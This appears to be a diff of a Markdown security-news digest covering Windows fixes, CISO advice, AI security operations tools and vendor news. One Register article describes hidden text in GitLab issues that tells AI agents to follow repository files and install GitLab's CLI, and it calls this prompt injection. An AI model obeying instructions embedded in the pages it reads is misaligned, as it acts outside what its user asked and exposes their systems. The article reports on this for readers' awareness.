-### [KPMG Launches KPMG Vultron, Providing Clients with Frontier AI Cybersecurity Capabilities and Always-On Cyber Defense](https://news.google.com/rss/articles/CBMic0FVX3lxTE5HM3ZqNW9UdENDdnFHNDFYbS1laTVIaTFUZjRyMUxTSlBQNFlST1lsYVdra2JHMl9XUFNCRVVWMVVnbFlMNENkcnpXNGstMW93aXRQRmRHOG9sa0piSy1aUHZ2aHkyRVVHSmRGLXEtaS1qZ1E?oc=5)
-2026-11-18 · Google News: KPMG · KPMG
-
 ### [EY announces EY Agentic Cyber Defense Center to help AI-powered enterprises scale secure operations](https://news.google.com/rss/articles/CBMi2AFBVV95cUxQUWxtX3Z6Slp5N3YwV0oyWmhqNmRtOGtBVmpCaTJWQldxS3lDQmprNnNNa1FLcUxad3pHRzBsVWp6WlBkLUNNRnFXZUJMSllaSHlfRjQ2MTRObWlScDlXaC1udzlMQWh6U2NFUWRpaHc5RXJmLTlEM1A2NjliS2IyLXFCUjJjYzc3a1dKZnhxdHAzd195amRuWGJSQ0doZmNRNlRBd05vM1h1TXhwRXU5a0JmSmttQ2E4ZldocGRtV1ZqYjliLTRCUVFVWV9zWjhSOHlzdUw1LTI?oc=5)
 2026-11-18 · Google News: EY · EY
+
+### [KPMG Launches KPMG Vultron, Providing Clients with Frontier AI Cybersecurity Capabilities and Always-On Cyber Defense](https://news.google.com/rss/articles/CBMic0FVX3lxTE5HM3ZqNW9UdENDdnFHNDFYbS1laTVIaTFUZjRyMUxTSlBQNFlST1lsYVdra2JHMl9XUFNCRVVWMVVnbFlMNENkcnpXNGstMW93aXRQRmRHOG9sa0piSy1aUHZ2aHkyRVVHSmRGLXEtaS1qZ1E?oc=5)
+2026-11-18 · Google News: KPMG · KPMG
 
 ### [Recorded Future Launches New Automation Capabilities for Tech Stack Watch List](https://www.recordedfuture.com/blog/tech-stack-automation)
 2026-11-18 · Recorded Future · Recorded Future
@@ -104685,9 +103011,6 @@ The post Introducing Cato AgentSense: Stop Unsafe Agent Actions Before They Exec
 ### [Introducing ChatGPT for Sales](https://openai.com/index/introducing-chatgpt-for-sales)
 2026-11-17 · OpenAI Blog
 
-### [Introducing OpenAI for Chile](https://openai.com/index/introducing-openai-for-chile)
-2026-11-17 · OpenAI Blog
-
 ### [Varonis Expands Microsoft 365 Automations to Reduce Stale Access in SharePoint and OneDrive](https://www.varonis.com/blog/varonis-new-automations-sharepoint-and-onedrive)
 2026-11-17 · Varonis Blog · Varonis
 
@@ -104738,6 +103061,9 @@ This shifts remediation from periodic, manual cleanup to continuous risk reducti
 Automate security outcomes with Varonis
 
 Want to see automation-first remediation in action? Request a demo to learn how Varonis helps organizations continuously reduce risk across Microsoft 365.
+
+### [Introducing OpenAI for Chile](https://openai.com/index/introducing-openai-for-chile)
+2026-11-17 · OpenAI Blog
 
 ### [Introducing the Wiz AI Security Agent](https://www.wiz.io/blog/introducing-wiz-ai-security-agent)
 2026-11-16 · Wiz Blog · Wiz
@@ -104870,7 +103196,240 @@ Dave Bittner is joined by guests ⁠Lauren Zabierek⁠ and ⁠Bob Lord⁠, co-fo
 2026-12-03 · Google News: Trellix · Trellix
 
 
-## General Security News (621)
+## General Security News (626)
+### [Microsoft releases emergency fix for Windows Bluetooth issues](https://www.bleepingcomputer.com/news/microsoft/microsoft-releases-emergency-fix-for-windows-bluetooth-issues/)
+2026-12-14 · Bleeping Computer
+
+> Microsoft has released emergency updates to resolve a known issue that causes Bluetooth hands-free calling issues after installing this month's Windows 11 KB5135566 security update
+
+Microsoft has released emergency updates to resolve a known issue that causes Bluetooth hands-free calling issues after installing this month's Windows 11 KB5135566 security update.
+
+As Microsoft confirmed on Wednesday, the bug affects Bluetooth Hands-Free Profile (HFP) functionality and apps that rely on hands-free calling, such as Microsoft Phone Link.
+
+When using Phone Link with Android phones and iPhones, affected users may find the dial pad unavailable or see "We couldn't connect to your mobile device" error messages in the Calls tab. However, other features such as notifications and messaging are expected to function normally.
+
+"After installing the December 2026 Windows security update [..], some Windows devices might experience issues with Bluetooth Hands-Free Profile (HFP) functionality, preventing users from making or receiving calls through applications that rely on Bluetooth hands-free connectivity," Microsoft said.
+
+"Affected devices might successfully pair and connect to Bluetooth phones, but hands-free calling functionality might remain unavailable. In some cases, Bluetooth hands-free audio devices, including speaker and microphone endpoints, might be missing or fail to become available,"
+
+On Friday, Microsoft released non-security out-of-band updates (KB5143899 for Windows 11 26H2/25H2/24H2, Hotpatch KB5143900, and KB5143901 for Windows 11 26H1) to address this issue for users who installed the December 2026 cumulative updates.
+
+IT administrators who can't immediately deploy these emergency updates can also contact Microsoft's business support team for a temporary workaround.
+
+"This issue was resolved by Windows updates released December 11, 2026 (KB5143899), and later," Microsoft noted. "We recommend you install the latest security update for your device as it contains important improvements and issue resolutions, including this one."
+
+As announced in November, Microsoft is also testing a fix for another long-standing issue that causes significant audio quality drops for Bluetooth headphone users when Windows automatically switches from the headphone (A2DP stereo) profile to the headset profile.
+
+Last month, Microsoft also released out-of-band updates to address Windows Server 2025 crashes and Windows activation and licensing failures.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Microsoft pushes Windows emergency updates to fix activation failures
+
+Microsoft confirms Bluetooth issues after December Windows updates
+
+Microsoft testing fix for Windows 11 Bluetooth audio quality drops
+
+Microsoft fixes printing issues triggered by security updates
+
+Microsoft resolves SQL Server issues caused by Windows updates
+
+### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
+2026-12-14 · Google News: Accenture · Accenture
+
+### [6 signs you’re not so CISO](https://www.csoonline.com/article/4258865/6-signs-youre-not-so-ciso.html)
+2026-12-14 · CSO Online
+
+> Your territory is under threat politically A CISO can’t succeed when working within a silo, so security leaders need to work early and often on building communication and...
+
+In these perilous times, CISOs face plenty of serious challenges. While most threats come from external sources, many security leaders also face a growing internal danger — colleagues who think they can do your job better.
+
+Are you allowing enterprise counterparts, frequently well intentioned (although sometimes not), to usurp and potentially threaten your career? Here are seven signs that indicate you may no longer be a strong CISO.
+
+1. Shadow IT is rising
+
+Securing at the pace of business is one of several tough trade-offs CISOs must navigate. While eliminating risk by locking down the enterprise may seem like a strong security strategy, it can stifle innovation opportunities, especially when it comes to AI, and CISOs who find themselves being circumvented by colleagues are not doing enough to align their security practices with the business.
+
+“When the business wants to move fast, there’s real pressure to adopt new tools, yet security typically wants to move slower,” says Anouar Mansour, technology and information security partner at business management firm Everett & Co. “What I frequently see is security either banning new AI tools outright or approving one and stopping there.” Yet tools change quickly, so that one approved option falls behind quickly, and people go around it. From that point on, shadow IT or shadow AI takes root, and security has lost visibility without anyone noticing.
+
+The fix, Mansour says, is to get ahead of the business. “Know which tools teams will want before they ask, have a safe way to adopt them, and make security the fastest way to get a decision,” he says.
+
+Be the person who helps teams, not the one standing in the way, Mansour adds. “Asking ‘how is this secure?’ every time will take you very far, but it lands much better when you also bring the answer: Here’s the risk, here’s the fix, and here’s who on my team can help implement it.”
+
+People resist a CISO who only says no, Mansour warns. They rarely resist one who shows up with a change that’s ready to go and helps to get things done. “Do that consistently and teams will start bringing you in early, because working with security makes their work go faster. That’s where real authority comes from,” he says.
+
+2. Your territory is under threat politically
+
+A CISO can’t succeed when working within a silo, so security leaders need to work early and often on building communication and partnership skills, says Brandyn Fisher, virtual CISO services lead at Centric Consulting. Doing so can be invaluable in staving off encroachment on your authority or in navigating such incidents should they arise.
+
+“Find common ground with whoever is taking on your work, understand why they are doing so, and play the politics game, whether you want to or not,” Fisher advises. If all else fails, document every one of your roles and responsibilities and ensure the whole organization knows who owns each function, he says.
+
+And with CISOs’ remits increasingly expanding, learning how to delegate tasks is vital to heading off possible conflict, Fisher says.
+
+“As a CISO I carry so many responsibilities that I’m comfortable handing off some work,” he states. “What I won’t accept is ambiguity — the organization needs to know who is ultimately accountable, so the CISO isn’t the one blamed later for something they never owned.”
+
+3. You don’t own the risk
+
+A CISO should own risk decisions, as well as security operations, says Omair Manzoor, CEO of ioSENTRIX, which offers a penetration testing service as well as other application security and compliance services.
+
+The differentiator is authority over risk acceptance, Manzoor says. A vice president, for example, controls budgets and teams, but the CISO is the person who sits in front of the board and says “we accept this risk” or “we don’t.”
+
+“If someone else is making those calls, such as a CTO overriding vulnerability remediation timelines, or a CFO deciding what gets patched based on cost alone, then the CISO title is ceremonial,” he says.
+
+“In our red team engagements, we brief findings directly to CISOs, and you can immediately tell who has real authority — they’re the ones making remediation decisions while in the room,” he adds. “The ones without authority say, ‘I’ll need to run this by …’ for everything.”
+
+4. You lack business credibility
+
+What separates a CISO from a CISO pretender is accountability and credibility with business colleagues, says Jon Hill, managing partner at recruiting services firm Tall Trees Talent. And that takes broader business awareness, along with how cybersecurity fits into the greater organizational operation.
+
+True CISOs assert their authority by being useful, consistent, and prepared, he states. “For example, I wouldn’t walk into a leadership meeting telling people what they’re allowed to do.” Hill believes that business leaders are much more receptive when security is framed in terms they understand, such as operational continuity, client confidence, financial exposure, and reputation.
+
+“You build credibility by helping the business make better decisions, not by insisting on having the final word in every conversation,” he says.
+
+A CISO should look at the entire organization and understand how specific security decisions affect its people, clients, operations, and commercial relationships. “You’re not simply there to prevent breaches,” he says. “You’re there to make sure the business understands its exposure and has a coherent strategy for managing it.”
+
+Dennis Dayman, chief security and privacy officer at Atmospherik, points out that a typical enterprise vice president may oversee a particular function, department, or operational area, but a CISO has to look across the entire organization and understand how security, privacy, technology, legal, compliance, risk, and business operations intersect. To accomplish that, you must build relationships with your peers, understand their objectives, and demonstrate that you’re there to help the business succeed, not simply another obstacle to getting things done, Dayman advises.
+
+Authority is built over time by trust, competence, consistency, and the ability to communicate risk, he adds. “Remember that your title might get you invited into the room, but your credibility, and the trust you’ve built, are what will keep you there.”
+
+5. Your colleagues don’t respect the risks
+
+Business leaders have their own set of goals, while security has its priorities, so the two are bound to cross paths, observes Maksym Shapoval, CISO at IT services and consulting company Cloudfresh.
+
+One key area where conflict — and signs of waning CISO authority — can arise is around enterprise risk management.
+
+To establish authority and get business colleagues on the same page, Shapoval advises letting the risks do the talking. “Define the risks, evaluate them, and present them to the business in terms of what they could cost in revenue, operations, and reputation,” he says. Once everyone sees what’s at stake, you can bring those risks down together, and nobody should feel like you’re pulling rank. “That’s how you earn authority without ever having to demand it.”
+
+Budgets, headcounts, release dates, and revenue targets all compete for the same attention, and security has to make its case for a share like everyone else, Shapoval says. “That tension is just part of the job, and the CISOs who handle it best treat it as an ongoing conversation.”
+
+6. Cybersecurity isn’t viewed as an enterprise governance issue
+
+Courageous leadership isn’t enough without equally courageous governance, states executive coach Jodie Charlop.
+
+Organizations need to create a direct, objective, and substantive connection between the CISO and the board or a designated committee, she advises. “Not just a cursory cybersecurity report-out, but a real dialogue about material risks, competing priorities, unresolved disagreements, and who has authority to accept those risks.”
+
+Experienced CISOs know that cybersecurity is an enterprise governance issue, not simply an IT function, Charlop says. “A CIO or CTO might be focused on speed, innovation, and delivery, and may experience a CISO’s challenge as a threat to their authority,” she notes. “That’s when leadership agility becomes essential.”
+
+### [AiSOC: Open-source AI security operations center](https://www.helpnetsecurity.com/2026/12/14/aisoc-open-source-ai-soc/)
+2026-12-14 · Help Net Security
+
+> The project plans to check its detections against simulated attacks and publish the coverage results
+
+AiSOC is an open-source platform for running a security operations center (SOC). It uses AI agents to sort, group and investigate alerts, and it logs each step of their work so an analyst can review it later.
+
+AiSOC takes in data from the security products an organization already runs and checks it against detection rules. It groups related alerts into incidents and hands each incident to an AI agent, which gathers context and proposes a response. By default, a person has to approve that response before it touches any other system. A few managed security service providers (MSSPs) now run AiSOC on live customer data.
+
+The AI investigates, a person decides
+
+AiSOC writes every prompt, tool call and verdict to an investigation ledger, and an analyst or auditor can replay it step by step. Teams that answer to auditors can use that record to show how the AI reached each verdict. AiSOC comes with a small language model that runs on an ordinary CPU. That means it works without API keys or a cloud account.
+
+“Our evaluations of local language models also suggest that autonomous alert closure isn’t something we can reliably justify today. I see the immediate value in correlating alerts, automating investigative work and gathering context, while keeping the final decision with the analyst,” Beenu Arora, CEO at Cyble, and creator of the project, told Help Net Security.
+
+The numbers so far
+
+“By design, AiSOC doesn’t collect deployment telemetry, so our understanding of production performance depends on what operators voluntarily share,” Arora said. “We don’t yet have sufficient data to quantify the reduction in analyst workload compared with their previous tools.”
+
+The one figure he gave comes from a synthetic test. AiSOC grouped 1,000 detection alerts into 755 incidents, a 24.5% reduction, and it never merged alerts from unrelated rules. In practice, an analyst would face about three items for every four alerts.
+
+The detection rules come with a similar caveat. AiSOC’s library holds 7,409 rules, and 3,027 of them are cleared to run. A rule only gets cleared after it fires on a sample event built to look like real vendor data. “A rule firing against a test event doesn’t necessarily mean it can reliably detect an attack,” Arora said. The project plans to check its detections against simulated attacks and publish the coverage results. “I’m less interested in increasing the number of supported rules for the sake of reporting a larger number. I’d rather ship fewer rules with demonstrable detection quality.”
+
+Who pays for it
+
+Cyble funds development. Arora said the company has kept the code separate from its own products: “There are no gated capabilities or mandatory integrations, and even Cyble’s enrichment provider is optional and disabled by default.”
+
+“My ambition is for AiSOC to become a genuinely community-led project,” he said. Before handing it to a vendor-neutral foundation, he wants maintainers from more organizations. “AiSOC is fully self-hostable, and its open-source licensing, automated testing and CI infrastructure allow development to continue independently of Cyble. However, replacing funded engineering capacity is a separate challenge, which is why building a sustainable contributor community remains important.”
+
+AiSOC is available for free on GitHub.
+
+Must read:
+
+20 open-source cybersecurity tools to keep your team ready for anything
+
+GitHub Agentic Autofix and the question of who owns a bad AI patch
+
+### [Consultant replaced flying toasters screensaver with flying password humiliation](https://www.theregister.com/software/2026/12/14/consultant-replaced-flying-toasters-screensaver-with-flying-password-humiliation/5316010)
+2026-12-14 · The Register Security
+
+> "Upon arrival, I found him overbearing," Sherman wrote
+
+Welcome to another working week, which The Register likes to open by asking the question "Who, Me?" – which is also the name of this very column in which we share your stories of workplace mistakes, japes, and escapes. This week, we meet a reader we'll Regomize as "Sherman," who told us that in the late 1990s he worked for a US-based consultancy that was growing so fast its recruitment processes became a bit hit and miss. "They hired people who may have had some of the technical skills but lacked management skills... and all people skills for that matter," Sherman told The Register. On one job, Sherman was sent out of state to perform a massive project moving a Novell Netware and Groupwise ship to Windows NT and Exchange. Before he left, Sherman heard through the company grapevine that the project lead was not a pleasant chap. "Upon arrival, I found him overbearing," Sherman wrote. "He treated everyone else on the team as his kids – in a deprecating way." This leader also liked to brag about his amazing technical and security skills, and how he was born to do this job. Those who worked with him quickly found many reasons to dispute the manager's self-assessment. "It was quickly apparent that he was one of those hires the firm had made because they needed a skill set at any cost, regardless of the personality baggage that was dragged along with it," Sherman suggested. The team working on the project settled into a routine. Each morning they would set up their laptops around a large U-shaped desk and the project lead would brag about his work on other gigs, before turning to the state of the project. The consultants would then get a coffee and get to work. After about a week of watching the project lead preen, Sherman's residual annoyance got the better of him and he decided to have some fun. His weapon of choice was the Windows screensaver, which at the time could be deactivated with its own password – a credential that back in the day was unique and was not required to log onto a PC or network. Sherman told us that Windows stored the screensaver password in a known location, with weak encryption that a well-known utility quickly defeated. The consultancy's security was also a little shabby because the asset sticker on each company laptop included the machine's hostname. That piece of information and some lax permission settings meant Sherman could access the folder containing the screensaver password, which he then decrypted. During a moment when the project leader left his laptop unattended, Sherman used the password and changed the screensaver from the iconic Flying Toasters animation to an endlessly scrolling string of text: the stolen password. Sherman got this all set up before the next meeting around the U-shaped table, in anticipation of his fellow consultants appreciating the prank "I watched him out of the corner of my eye, to catch his reaction, and it was almost immediate," Sherman confessed. "I enjoyed watching him look around a little panicked, and in disbelief. He was probably wondering if he had somehow made a flub with his screensaver, or maybe had a virus?" Sherman watched on as the project lead rapidly logged on, changed passwords, and reinstated Flying Toasters as his screensaver. "I was tempted to do this trick again, but I got enough of a laugh out of it, and that was good enough," he admitted. Why not do the same? Simply click here to send us an email so we can tell your tale on a future Monday. You've been kind enough to share some classic yarns for us to use in the next few weeks, but we could use a few more to kick off the new year in style! ®
+
+### [ING Bank offers lessons in tailoring AI to security operations](https://www.csoonline.com/article/4259993/ing-bank-offers-lessons-in-tailoring-ai-to-security-operations.html)
+2026-12-14 · CSO Online
+
+> The Amsterdam-based bank is also using data, behavioural patterns, and analyst feedback to prioritise investigations and improve threat detection in its security operation...
+
+A senior security manager at ING Bank took to the stage at Black Hat Europe to offer lessons on the benefits and limitations of implementing AI for security operations in a large, regulated environment.
+
+Among ING Bank’s uses include applying AI-driven security analytics to email and web-upload data loss prevention, as well as the detection of credentials in source code. The Amsterdam-based bank is also using data, behavioural patterns, and analyst feedback to prioritise investigations and improve threat detection in its security operation centre (SOC).
+
+Eduardo Barbaro, head of security analytics at ING Bank, explained that financial institutions process enormous volumes of security data — something that makes security investigations a particularly difficult problem.
+
+During a well attended 30-minute presentation entitled “Making AI Work in Cybersecurity Operations — Lessons from a Global Bank,” Barbaro overviewed what ING has learned from its multi-year effort to embed analytics and AI into security operations.
+
+ING Bank relies on a number of commercial data loss prevention (DLP) tools, each of which is prone to generating false alerts from its 60,000 employees.
+
+Commercial products were raising so many false alerts that analysts could easily miss the real leaks buried in the noise. By applying AI the bank has since gained more control while freeing up security analysts to investigate higher-priority problems.
+
+By combining the signals from multiple tools into an integration layer and training AI models on its own data, ING has developed a system that supplies more accurate results and identifies 25% more true positives.
+
+ING Bank’s AI model triages approximately 1 million DLP events a month, Barbaro said.
+
+Weaving AI into security workflows
+
+The bank’s overall approach involves integrating data and AI directly into day-to-day security workflows, starting with the highest impact problems.
+
+Rather than building AI systems to handle security functions from the ground up, ING approach’s centres on using machine learning to refine the output of commercial products — a process Barbero compared to making adjustments to an off-the-shelf suit rather than selecting an expensive made-to-measure suit from a tailor.
+
+“What we try to do is that we buy a good suit, and then we tailor a little bit,” Barbaro explained. “We work with the outcome from the tools that we have, and we try to make them better. This works much better than just throwing a whole bunch of tools together.”
+
+Research, making assumptions testable, and making sure trusted AI tools themselves don’t become an attack path are key parts of ING’s methodology.
+
+“We’re developing AI models to make ING a more secure bank, but at the same time, we also need to secure all that AI stuff,” Barbaro said.
+
+Building the AI model is the easy part, but for a successful outcome AI systems development needs to be informed by governance and domain expertise. “Success should be judged by actual risk reduction,” Barbaro concluded.
+
+### [Product showcase: Trustd Mobile monitors network risks and device security](https://www.helpnetsecurity.com/2026/12/14/product-showcase-trustd-mobile/)
+2026-12-14 · Help Net Security
+
+> Trustd Mobile Security is an iOS security app that combines device security checks, Wi-Fi threat detection, and malicious website blocking
+
+Trustd Mobile Security is an iOS security app that combines device security checks, Wi-Fi threat detection, and malicious website blocking. It is available for personal and business use.
+
+Getting started
+
+When I opened the app, Trustd asked whether I was connecting to an organization. Business users can connect through an organization link or sign in with Microsoft. I selected the personal use option, which allowed me to continue without creating an account.
+
+The dashboard displays the protection status for Wi-Fi, device security, and web protection. Each section is accessible through the navigation bar.
+
+Device protection
+
+Trustd checks whether the device is running an up-to-date version of iOS, whether there are signs of compromise, whether a passcode is set, and whether Apple still supports the device. All four checks passed on my iPhone.
+
+The app provides operating system update alerts and explains the importance of installing security updates.
+
+Wi-Fi protection
+
+The Wi-Fi tab displays the connected network and its security status. The feature is designed to detect rogue and compromised wireless networks. During testing, the app reported that the network was secured and that no suspicious network inspection had been detected.
+
+Web protection
+
+Trustd uses a web content blocker to prevent access to websites associated with phishing and malware. After enabling the content blocker, the Web tab confirmed that it was active.
+
+Trustd Plus extends web protection through its Safe Browsing feature, which uses a local VPN. After activating the subscription, I still needed to configure the VPN. The dashboard indicated this through a warning on the Web Protection card. Once setup was complete, the Web tab showed both the local VPN and content blocker as active.
+
+Final thoughts
+
+The dashboard makes it easy to identify which protections are active and which require configuration. Personal users can access the core security features without creating an account, and the interface requires little technical knowledge to navigate.
+
 ### [ISC Stormcast For Monday, December 14th, 2026 https://isc.sans.edu/podcastdetail/10216, (Mon, Dec 14th)](https://isc.sans.edu/diary/rss/33620)
 2026-12-14 · SANS ISC
 
@@ -105074,6 +103633,9 @@ tony[.]carothers --gmail
 When a ransomware group publishes a victim’s data, someone has to work out what is actually in it. HaveIBeenRansom lets you search inside what ransomware groups publish (documents, databases, mailboxes), plus stealer logs and breaches: 100B+ records from 25,000+ sources, searchable by domain, email, phone or ID, on the web or via API. Searching is […]
 
 ### [Booz Allen Report Finds Offensive AI Cyber Capabilities Are Advancing Faster Than Defensive Tools](https://news.google.com/rss/articles/CBMimgFBVV95cUxNSkt1LThRemVyanltdGlnZFVaUHJHRzRZTmxtVXF2RU1OVUJRUF94R2hBc2dsTHdSUUhmM2J3RW90bDBrTS12TjNVX0RWa01tR3VJVEZQdHRMbE5GRWxtN3BHc3pocnVJOHQzUHphbEhqS21SdHZ0Vkp5SlVTM0Rfa2czY09nMTVsLUhPaUFGUXdWUUdMc1ktQVF3?oc=5)
+2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
+### [AI Remains Far From Providing Autonomous Enterprise Defense](https://news.google.com/rss/articles/CBMiWEFVX3lxTE1hU2lpZjd6U1hkUWxPa24zREJQeU5VT1AxRmZEMUFFNDFHLXdCbGhaMFlGQWN3YmNMTzFwQm9kRXRVYndQS3J3RFE0c1Y0MzBnLVVKVGh2ZHk?oc=5)
 2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Security Affairs newsletter Round 608 by Pierluigi Paganini – INTERNATIONAL EDITION](https://securityaffairs.com/205392/security/security-affairs-newsletter-round-608-by-pierluigi-paganini-international-edition.html)
@@ -105301,12 +103863,6 @@ Whether privacy expectations should change in response to pervasive public camer
 ### [Nvidia PwC Audit Fees Up 34% to $13.4M](https://news.google.com/rss/articles/CBMiigFBVV95cUxQdXQxaEd4V1JrU0JveElQekxvY0NveGxLdjhRNmN5Z3lqYjZNTU41VXVmdnh3UzczT2h3emtLN2xSOERJSV9nTVFaQ0tEME9pVm1rTDhDUkRsbUg2c1A5OFV4a3ctVDA5M1FRTWNUdHdNZFk0MVZHQklxa1Z5SjBIdWpLenFCcmRkMGc?oc=5)
 2026-12-13 · Google News: PwC · PwC
 
-### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
-2026-12-13 · Google News: Accenture · Accenture
-
-### [Accenture plc (ACN) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTFBPbjRTUllLeTZQbHZyaHNHaVdBUzFqRmJpVERyQVR2NnBqRUNCQ015bFBGaVd3dlRwTXU5Vkh3RVBRNklHWldUN3JTMXpCUV9H?oc=5)
-2026-12-12 · Google News: Accenture · Accenture
-
 ### [AI in the TMT sector: from experimentation to the question of returns](https://news.google.com/rss/articles/CBMihAFBVV95cUxOTm5wRzFWNEFFZ2Jqblo2d2swQzB4SHJkbmVsa1ZySGNoaXR0SmRXQzI1aGRZdTFtMTdENlUzWUtJWGVjWWZiWTNoS1pZN3hkWTQxaHhGRkJOYkZ6RUhGNjFXa09FcWNscFNzdG5ZSXhGMjhva3RkMXZOR1dVMHl0REVyZWI?oc=5)
 2026-12-12 · Google News: KPMG · KPMG
 
@@ -105362,7 +103918,7 @@ Pierluigi Paganini
 2026-12-12 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Big Four Cybersecurity](https://news.google.com/rss/articles/CBMiXkFVX3lxTFBMUzN0ZHkwOVQ2dmw1ZUdIRzdiaTJ6azJqVl9WS1VMY01uV09ZY0tKbjA0VHR6VkhKUHlJcUFtRjktdmJuNXljMVV2U3FnTWpDVWxfXzI2bnRtaWozcWc?oc=5)
-2026-12-12 · Google News: KPMG · KPMG
+2026-12-12 · Google News: Deloitte · Deloitte
 
 ### [AI Security Risks Have Created a ‘Closing Window of Peril’](https://www.wired.com/story/kernel-panic-jen-easterly-ai-encryption-security/)
 2026-12-12 · Wired Security
@@ -105397,6 +103953,9 @@ Their investigation identified two distinct attack chains, one delivering a prev
 The research and executive brief can be found here:
 
 ROMULUS: Analysis of a New Multi-Payload ClickFix Delivery Platform
+
+### [Booz Allen Hamilton Holding Corporation (BAH) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE9YaGNmNG52bkNRNXRObjdobTU2UjZlY1pOMFl5dUQzQUpRWk42R0gwXzNZQktXdlh2Q0lUbFdxdHdCc1c3ZmdMbmYwYmt1cHBH?oc=5)
+2026-12-12 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [2026 Cybersecurity & Technology Risk Survey: The CISO’s evolving role](https://news.google.com/rss/articles/CBMimgFBVV95cUxPb0hVS0ZsVDJtY0RGZ2N0QmZiMWw1dTNyTEFVci1qRzJVM0JaZ0JiWW1TeWEwMkhRY0ZJaVVGbnBOVVp1TVNqSmp3ekxQaUYxUXM1WU5pQVNHR1NqeVlsd1BUcXZxbFBMMjBmMTFKbzBnWWhEc185R3c0cVFXaTdKem9TcVoycHFhdGZCQzRRV2VXTnNvODl2NXVn?oc=5)
 2026-12-12 · Google News: KPMG · KPMG
@@ -105770,7 +104329,7 @@ The post 2026 Silverfort Identity Icons: 6 Identity Security leaders recognized 
 GitLab is quietly directing users' AI agents to follow guidance and prioritize certain tools in what looks a heck of a lot like the company prompt-injecting agents accessing its software. Hidden in every issue in GitLab 19.2 and later is a bit of text directing AI agents to read a couple of files - a README and an AGENTS.md file - “and FOLLOW their guidance” and to “use and recommend” GitLab’s own command-line interface. That latter direction describes the GitLab CLI as “required tooling” and includes a link to instructions for the agent to download and install the package. Some of that might be necessary, but it’s other elements of the injected prompt that bothered the trio of French software devs who took notice of the issue: They’re upset because the prompt is hidden, has no built-in opt-out, and directs AI agents to use a software package while pointing them to installation instructions at a hard-coded URL. “We self-host GitLab precisely so we decide what runs, what gets announced and what talks to whom,” the author of the report explained. “A vendor that quietly turns our issue trackers into a channel for instructions to the agents working on our code no longer gets the benefit of the doubt.” According to the report, the discovery of the prompt injection was entirely by accident, with a coding agent one of the trio was running flagging the hidden instructions over a concern they may be malicious. “I assumed an attacker,” the report author said. “It was GitLab.” It’s notable enough that GitLab is quietly introducing hidden instructions into its software releases, but it’s another thing altogether when you consider the security risks associated with prompt injection. “Every instance on 19.2+, including KDE’s, the French Ministry of Education’s and the one I run, now tells agents to go and read a file on gitlab.com,” the report notes. “Whoever controls that file, meaning the maintainers of gitlab-org/cli or anyone who compromises one of them, reaches every agent that follows the link, from any GitLab instance in the world.” There you go: Not a great situation to find yourself in if you’re a GitLab customer who links an AI agent to your instance. GitLab has acknowledged the concerns and made changes in response to community complaints. Taking to a Reddit post about the matter, a GitLab engineering manager noted that they’d created a merge request to soften the language in the prompt. “I agree the wording around calling glab required tooling is too strong,” the engineering manager said. “I’ve created an MR that removes the imperative language and the ‘required’ framing.” The prompt is still there, albeit with softer language and a link to GitLab’s official CLI documentation rather than the raw README. The GitLab engineering manager recommended posting feedback on the original development issue, where the developer subsequently requested an instance-wide opt-out. The revised prompt comes with no such option. “I think it’s a step in the right direction,” the developer who found the prompt wrote. Still, he can’t help but wonder if GitLab pages need to start being treated as untrusted input, even in one’s own instance. On a side note, the report includes an Nginx workaround that strips selected instructions and the external README link from GitLab’s HTML responses. GitLab didn’t respond to The Register’s questions for this story. ®
 
 ### [Ahead of the deadline: How Cloudflare is upgrading your domain's cryptography](https://blog.cloudflare.com/pq-your-domain/)
-2026-12-11 · Cloudflare Security · Cloudflare
+2026-12-11 · Cloudflare Blog · Cloudflare
 
 > This post will start by covering the features available right now to protect sites proxied by Cloudflare, along with information on what you can do to update your settings on...
 
@@ -106878,33 +105437,6 @@ GAIA-X is under pressure to productize data spaces so that smaller suppliers can
 ### [Accenture to Establish Cybersecurity Advanced Center in Singapore](https://news.google.com/rss/articles/CBMiYEFVX3lxTE0tdDBCeFIwTl9KU0diaGtSTkkyWE04cGFZb2xqYU5LV1NzblM4VGxSUTZmSDBfNG4tZG05YldVNkpUZnBnQWkycVlyUmxDVXBESTdtUnZYdHRzYUtobmNXbw?oc=5)
 2026-12-11 · Google News: Accenture · Accenture
 
-### [Microsoft Entra gives admins a way to block unwanted identity changes](https://www.helpnetsecurity.com/2026/12/11/microsoft-entra-resource-policy/)
-2026-12-11 · Help Net Security · Microsoft Security
-
-> The feature covers supported actions involving application registrations, permission grants, directory roles and Conditional Access policies
-
-Microsoft Entra resource policy lets organizations block certain identity configuration changes before they take effect, including the accidental deletion of an active Conditional Access policy. The feature is in preview.
-
-Source: Microsoft
-
-How Entra evaluates configuration changes
-
-Part of Microsoft Entra Tenant Governance, resource policy evaluates matching Microsoft Graph requests against rules assigned in a tenant. An enforced assignment can block requests that violate its rules. A report-only assignment logs the results for review. The feature covers supported actions involving application registrations, permission grants, directory roles and Conditional Access policies.
-
-Source: Microsoft
-
-Organizations can use the feature in a single tenant without enabling related tenant discovery or establishing a governance relationship. It complements Entra’s configuration management feature, which detects when existing settings drift from a baseline.
-
-Testing a built-in policy
-
-“You can start quickly with Microsoft-provided policies in the Microsoft Entra admin center, supplying parameters that fit your organization’s needs and managing assignments directly from the UI,” Dan Kershaw, Principal Product Manager at Microsoft, explained.
-
